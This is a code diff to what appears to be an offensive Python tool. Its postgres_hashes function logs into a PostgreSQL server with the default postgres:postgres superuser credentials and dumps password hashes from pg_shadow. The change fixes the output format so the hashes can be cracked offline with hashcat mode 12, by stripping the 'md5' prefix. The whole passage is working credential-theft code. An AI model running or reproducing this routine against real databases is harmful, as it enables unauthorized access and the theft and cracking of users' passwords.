@@ -901,7 +901,8 @@ def mysql_hashes(host: str, port: int = 3306, timeout: float = 20) -> dict:
 
 def postgres_hashes(host: str, port: int = 5432, timeout: float = 20) -> dict:
     """Dump pg_shadow hashes over the default postgres superuser login, for OFFLINE
-    cracking. Emit the hashcat -m 12 format 'md5<hash>:<user>'."""
+    cracking. pg_shadow stores 'md5<hash>'; hashcat -m 12 wants '<hash>:<user>' (the
+    user is the salt) with no 'md5' prefix, so strip it."""
     uri = f"postgresql://postgres:postgres@{host}:{port}/postgres"
     argv = ["psql", uri, "-At", "-F", ":", "-c",
             "SELECT passwd, usename FROM pg_shadow WHERE passwd IS NOT NULL;"]
@@ -915,7 +916,7 @@ def postgres_hashes(host: str, port: int = 5432, timeout: float = 20) -> dict:
                 continue
             passwd, usename = ln.split(":", 1)
             if passwd.startswith("md5"):
-                hashes_out.append(f"{passwd}:{usename}")
+                hashes_out.append(f"{passwd[3:]}:{usename}")   # drop 'md5' for -m 12
                 users.append(usename)
     return {"users": users, "hashes": hashes_out, "argv": argv,
             "raw": out + (("\n" + err) if err else ""), "started_at": started,
